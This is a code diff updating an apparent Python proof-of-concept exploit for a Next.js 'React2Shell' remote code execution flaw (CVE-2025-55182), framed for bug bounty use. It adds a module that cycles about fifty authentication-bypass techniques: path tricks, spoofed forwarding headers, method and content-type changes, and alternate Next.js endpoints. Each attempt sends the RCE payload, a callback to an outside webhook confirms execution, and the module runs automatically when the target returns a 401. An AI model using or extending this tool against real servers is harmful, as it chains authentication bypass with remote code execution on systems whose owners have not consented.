@@ -3,8 +3,14 @@
 Math-based PoC - Demonstrates code execution with harmless calculation
 This attempts to trigger actual code execution on the server to prove RCE
 
-Version: v2.17
+Version: v2.18
 Updated: December 2025
+
+v2.18 Changes:
+- Added --auth-bypass flag to test common 401 bypass techniques
+- Tests path manipulation, header injection, method variation
+- Automatic bypass testing when 401 encountered
+- Reports successful bypasses for bug chain documentation
 
 v2.17 Changes:
 - Added user-agent rotation (matches scanner style)
@@ -123,6 +129,232 @@ def handle_ssl_error(e, url):
         print(f"    [!] Connection refused - host may be internal/unreachable")
     else:
         print(f"    [!] SSL/Connection Error: {str(e)[:100]}")
+
+
+def generate_auth_bypass_attempts(base_url, endpoint):
+    """
+    Generate various auth bypass attempts for testing.
+    Returns list of (description, method, url, extra_headers) tuples.
+    """
+    from urllib.parse import urlparse, urlunparse
+    parsed = urlparse(base_url)
+    host = parsed.netloc
+    scheme = parsed.scheme
+
+    bypasses = []
+
+    # === PATH MANIPULATION ===
+    path_variations = [
+        (f"{endpoint}/", "Trailing slash"),
+        (f"{endpoint}.", "Trailing dot"),
+        (f"{endpoint}%00", "Null byte"),
+        (f"{endpoint}%20", "Trailing space (encoded)"),
+        (f"//{endpoint}", "Double slash prefix"),
+        (f"{endpoint}//", "Double slash suffix"),
+        (f"{endpoint}/.", "Slash-dot suffix"),
+        (f"{endpoint}..;/", "Path traversal semicolon"),
+        (f"{endpoint}%2f", "Encoded slash suffix"),
+        (endpoint.upper(), "Uppercase path"),
+        (endpoint.replace('_', '%5f'), "Encoded underscore"),
+        (f"{endpoint}?", "Empty query string"),
+        (f"{endpoint}#", "Empty fragment"),
+        (f"{endpoint};", "Semicolon suffix"),
+    ]
+
+    for path, desc in path_variations:
+        url = f"{scheme}://{host}{path}"
+        bypasses.append((f"Path: {desc}", "POST", url, {}))
+
+    # === METHOD VARIATION ===
+    base_test_url = f"{scheme}://{host}{endpoint}"
+    for method in ["GET", "PUT", "PATCH", "OPTIONS"]:
+        bypasses.append((f"Method: {method}", method, base_test_url, {}))
+
+    # === HEADER INJECTION (Reverse Proxy Bypass) ===
+    header_bypasses = [
+        {"X-Original-URL": endpoint},
+        {"X-Rewrite-URL": endpoint},
+        {"X-Forwarded-For": "127.0.0.1"},
+        {"X-Forwarded-Host": "localhost"},
+        {"X-Real-IP": "127.0.0.1"},
+        {"X-Custom-IP-Authorization": "127.0.0.1"},
+        {"X-Forwarded-For": "127.0.0.1", "X-Forwarded-Host": "localhost"},
+        {"Host": "localhost"},  # Override host
+        {"X-Host": "localhost"},
+        {"X-Forwarded-Server": "localhost"},
+        {"X-HTTP-Host-Override": "localhost"},
+        {"Forwarded": "for=127.0.0.1;host=localhost"},
+    ]
+
+    for headers in header_bypasses:
+        header_desc = ", ".join(f"{k}={v}" for k, v in headers.items())
+        bypasses.append((f"Header: {header_desc[:50]}", "POST", base_test_url, headers))
+
+    # === CONTENT-TYPE VARIATION ===
+    content_types = [
+        "application/json",
+        "application/x-www-form-urlencoded",
+        "text/plain",
+        "application/xml",
+        "",  # No content-type
+    ]
+
+    for ct in content_types:
+        ct_desc = ct if ct else "(none)"
+        bypasses.append((f"Content-Type: {ct_desc}", "POST", base_test_url, {"Content-Type-Override": ct}))
+
+    # === NEXT.JS SPECIFIC ===
+    nextjs_headers = [
+        {"Next-Action": ""},  # Empty action
+        {"Next-Action": "__next_action__"},
+        {"Next-Router-State-Tree": "[]"},
+        {"RSC": "1"},
+        {"Next-Router-Prefetch": "1"},
+    ]
+
+    for headers in nextjs_headers:
+        header_desc = ", ".join(f"{k}={v}" for k, v in headers.items())
+        bypasses.append((f"Next.js: {header_desc}", "POST", base_test_url, headers))
+
+    # === ALTERNATIVE ENDPOINTS ===
+    alt_endpoints = [
+        "/api/__nextjs_action",
+        "/__nextjs_original-stack-frame",
+        "/_next/data/development/index.json",
+        "/_next/data/BUILD_ID/index.json",
+        "/api/rsc",
+        "/api/invoke",
+        "/_next/rsc/",
+        "/_rsc",
+    ]
+
+    for alt_ep in alt_endpoints:
+        url = f"{scheme}://{host}{alt_ep}"
+        bypasses.append((f"Endpoint: {alt_ep}", "POST", url, {}))
+
+    return bypasses
+
+
+def test_single_bypass(bypass_info, payload, proxies, timeout, verify, callback_url=None):
+    """
+    Test a single auth bypass attempt.
+    Returns (success, status_code, response_preview) tuple.
+    """
+    desc, method, url, extra_headers = bypass_info
+
+    headers = {
+        'Content-Type': 'text/x-component',
+        'Next-Action': 'test',
+        'User-Agent': get_random_user_agent(),
+        'X-Security-Test': 'true',
+        'X-Bug-Bounty-Handle': 'apskis',
+    }
+
+    # Handle content-type override
+    if 'Content-Type-Override' in extra_headers:
+        ct = extra_headers.pop('Content-Type-Override')
+        if ct:
+            headers['Content-Type'] = ct
+        else:
+            del headers['Content-Type']
+
+    # Merge extra headers
+    headers.update(extra_headers)
+
+    try:
+        if method == "GET":
+            response = requests.get(url, headers=headers, timeout=timeout, verify=verify, proxies=proxies)
+        elif method == "PUT":
+            response = requests.put(url, headers=headers, json=payload, timeout=timeout, verify=verify, proxies=proxies)
+        elif method == "PATCH":
+            response = requests.patch(url, headers=headers, json=payload, timeout=timeout, verify=verify, proxies=proxies)
+        elif method == "OPTIONS":
+            response = requests.options(url, headers=headers, timeout=timeout, verify=verify, proxies=proxies)
+        else:  # POST
+            response = requests.post(url, headers=headers, json=payload, timeout=timeout, verify=verify, proxies=proxies)
+
+        # Success = not 401/403
+        success = response.status_code not in [401, 403]
+        return (success, response.status_code, response.text[:200])
+
+    except Exception as e:
+        return (False, "ERROR", str(e)[:100])
+
+
+def run_auth_bypass_tests(target_url, endpoint, payload, proxies, timeout, verify, callback_url=None):
+    """
+    Run all auth bypass tests and report results.
+    """
+    print(f"\n{'='*60}")
+    print("[\033[96mAUTH BYPASS TESTING\033[0m]")
+    print(f"{'='*60}")
+    print(f"[*] Testing {len(generate_auth_bypass_attempts(target_url, endpoint))} bypass techniques...")
+    print(f"[*] Looking for non-401/403 responses...\n")
+
+    bypasses = generate_auth_bypass_attempts(target_url, endpoint)
+    successful_bypasses = []
+    interesting_responses = []
+
+    for i, bypass_info in enumerate(bypasses):
+        desc, method, url, _ = bypass_info
+
+        # Rate limit to avoid overwhelming target
+        if i > 0 and i % 10 == 0:
+            time.sleep(1)
+
+        success, status, preview = test_single_bypass(bypass_info, payload, proxies, timeout, verify, callback_url)
+
+        if success:
+            if status == 200:
+                print(f"[\033[92m✓\033[0m] {desc}: HTTP {status} - \033[92mPOTENTIAL BYPASS!\033[0m")
+                successful_bypasses.append({
+                    'technique': desc,
+                    'method': method,
+                    'url': url,
+                    'status': status,
+                    'response_preview': preview
+                })
+            elif status not in [401, 403, 404, "ERROR"]:
+                print(f"[\033[93m?\033[0m] {desc}: HTTP {status} - Interesting response")
+                interesting_responses.append({
+                    'technique': desc,
+                    'method': method,
+                    'url': url,
+                    'status': status,
+                    'response_preview': preview
+                })
+        # Don't print failures to reduce noise
+
+    # Summary
+    print(f"\n{'='*60}")
+    print("BYPASS TEST RESULTS")
+    print(f"{'='*60}")
+
+    if successful_bypasses:
+        print(f"\n[\033[92mSUCCESS\033[0m] Found {len(successful_bypasses)} potential bypass(es)!")
+        print(f"[!] These returned HTTP 200 - may allow unauthenticated access\n")
+        for bp in successful_bypasses:
+            print(f"  • {bp['technique']}")
+            print(f"    URL: {bp['url']}")
+            print(f"    Method: {bp['method']}")
+            print(f"    Response: {bp['response_preview'][:100]}...")
+            print()
+        print(f"[\033[91mCRITICAL\033[0m] If callback received, this is AUTH BYPASS + RCE chain!")
+
+    if interesting_responses:
+        print(f"\n[\033[93mINTERESTING\033[0m] Found {len(interesting_responses)} other non-blocked responses:")
+        for bp in interesting_responses:
+            print(f"  • {bp['technique']}: HTTP {bp['status']}")
+
+    if not successful_bypasses and not interesting_responses:
+        print(f"\n[✗] No bypasses found - all attempts returned 401/403/404")
+        print(f"    The endpoint appears to have proper authentication")
+
+    return {
+        'successful_bypasses': successful_bypasses,
+        'interesting_responses': interesting_responses,
+        'total_tested': len(bypasses)
+    }
 
 
 def create_math_payload():
@@ -379,7 +611,7 @@ def send_math_poc(target_url, endpoint='/_next/rsc', proxy=None, callback_url=No
 
 def main():
     parser = argparse.ArgumentParser(
-        description='Math-based React2Shell PoC v2.17 - Demonstrates code execution with calculation',
+        description='Math-based React2Shell PoC v2.18 - Demonstrates code execution with calculation',
         epilog='''
 Examples:
   # Basic (uses $PROXY if set):
@@ -388,13 +620,17 @@ Examples:
   # With callback verification (MOST CONVINCING):
   python3 math_poc.py -u https://target.com --callback https://webhook.site/YOUR-ID
 
-  # With explicit proxy:
-  python3 math_poc.py -u https://target.com --proxy "$PROXY"
+  # With auth bypass testing (tests ~50 bypass techniques):
+  python3 math_poc.py -u https://target.com --auth-bypass
+
+  # Auto bypass on 401 + callback:
+  python3 math_poc.py -u https://target.com --auth-bypass --callback https://webhook.site/YOUR-ID
 
   # Save evidence:
   python3 math_poc.py -u https://target.com -o math_evidence.json
 
 This attempts to prove RCE by executing a harmless math operation on the server.
+Auth bypass testing can discover 401 bypass → RCE chains.
         ''',
         formatter_class=argparse.RawDescriptionHelpFormatter
     )
@@ -406,12 +642,14 @@ This attempts to prove RCE by executing a harmless math operation on the server.
     parser.add_argument('-o', '--output', help='Save results to JSON')
     parser.add_argument('--timeout', type=int, default=15, help='Request timeout in seconds (default: 15)')
     parser.add_argument('--ca-cert', help='CA certificate bundle for internal sites')
+    parser.add_argument('--auth-bypass', action='store_true',
+                        help='Test auth bypass techniques (path manipulation, headers, methods)')
 
     args = parser.parse_args()
 
     print("""
 ╔═══════════════════════════════════════════════════════════════╗
-║           Math-based React2Shell PoC v2.17                    ║
+║           Math-based React2Shell PoC v2.18                    ║
 ║     Demonstrates code execution with harmless calculation     ║
 ║                  UPDATED: December 6, 2025                    ║
 ╚═══════════════════════════════════════════════════════════════╝
@@ -419,9 +657,30 @@ This attempts to prove RCE by executing a harmless math operation on the server.
 
     result = send_math_poc(args.url, args.endpoint, args.proxy, args.callback, args.timeout, args.ca_cert)
 
+    # Setup for bypass testing
+    bypass_results = None
+    proxies = None
+    if args.proxy:
+        proxies = {'http': args.proxy, 'https': args.proxy}
+    elif os.environ.get('PROXY'):
+        proxy = os.environ.get('PROXY')
+        proxies = {'http': proxy, 'https': proxy}
+
+    verify = args.ca_cert if args.ca_cert else False
+
+    # Run auth bypass tests if requested OR if we got a 401
+    if args.auth_bypass or (result and result.get('status') == 401):
+        if result and result.get('status') == 401 and not args.auth_bypass:
+            print(f"\n[\033[96mAUTO\033[0m] 401 detected - automatically testing auth bypasses...")
+
+        payload, _ = create_math_payload()
+        bypass_results = run_auth_bypass_tests(
+            args.url, args.endpoint, payload, proxies, args.timeout, verify, args.callback
+        )
+
     if result:
         print(f"\n{'='*60}")
-        print("RESULTS")
+        print("INITIAL TEST RESULTS")
         print(f"{'='*60}")
         print(f"Status: {result.get('status', 'unknown')}")
 
@@ -450,9 +709,24 @@ This attempts to prove RCE by executing a harmless math operation on the server.
             print(f"    The scanner detection + callback verification is sufficient for bug bounty")
 
         if args.output:
+            # Combine initial result with bypass results
+            output_data = result.copy()
+            if bypass_results:
+                output_data['auth_bypass_tests'] = bypass_results
             with open(args.output, 'w') as f:
-                json.dump(result, f, indent=2)
+                json.dump(output_data, f, indent=2)
             print(f"\n[+] Results saved to {args.output}")
+
+        # Final summary for auth bypass
+        if bypass_results and bypass_results.get('successful_bypasses'):
+            print(f"\n{'='*60}")
+            print("[\033[91mBUG CHAIN POTENTIAL\033[0m]")
+            print(f"{'='*60}")
+            print(f"[!] Auth bypass techniques found that return HTTP 200")
+            print(f"[!] If combined with RCE payload, this is a critical chain:")
+            print(f"    AUTH BYPASS → RCE (CVE-2025-55182)")
+            print(f"\n[!] Re-run with successful bypass technique + callback")
+            print(f"[!] to verify full exploitation chain")
 
 
 if __name__ == '__main__':
